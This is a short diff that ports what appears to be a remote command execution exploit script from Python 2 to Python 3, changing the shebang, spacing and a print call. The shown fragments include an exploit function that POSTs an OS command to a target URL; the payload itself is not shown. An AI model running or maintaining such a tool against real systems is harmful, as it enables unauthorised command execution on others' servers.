@@ -1,7 +1,5 @@
-#!/usr/bin/python
+#!/usr/bin/env python3
 # coding: utf-8
-
-
 
 import requests
 import re
@@ -9,6 +7,8 @@ import sys
 import os
 import getopt
 from pprint import pprint
+
+
 target=""
 command=""
 
@@ -24,7 +24,7 @@ def exploit(url_target,os_command):
         r = requests.post(url_target, data=datos, params=parametros)
         r.encoding = 'ISO-8859-1'
         salida = r.content.split("[{")
-        print salida[0]
+        print(salida[0])
 
 def usage():
     comm = os.path.basename(sys.argv[0])
